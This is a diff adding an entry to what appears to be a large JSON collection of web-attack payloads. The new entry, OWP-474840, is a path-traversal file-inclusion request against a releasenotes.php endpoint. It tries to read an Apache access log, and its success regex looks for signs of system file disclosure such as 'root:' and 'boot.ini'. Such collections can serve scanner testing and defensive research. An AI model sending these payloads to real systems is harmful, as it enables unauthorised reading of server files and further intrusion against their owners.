@@ -328271,5 +328271,16 @@
       "expected_status_code": 200,
       "success_regex": "root:|boot\\.ini|\\[extensions\\]"
     }
+  },
+  {
+    "payload_id": "OWP-474840",
+    "vulnerability_category": "Injection (LFI/RFI)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "GET /spywall/releasenotes.php?relfile=../../../../../usr/local/apache2/logs/access_log HTTP/1.0\\r\\n\\r\\n",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "root:|boot\\.ini|\\[extensions\\]"
+    }
   }
 ]
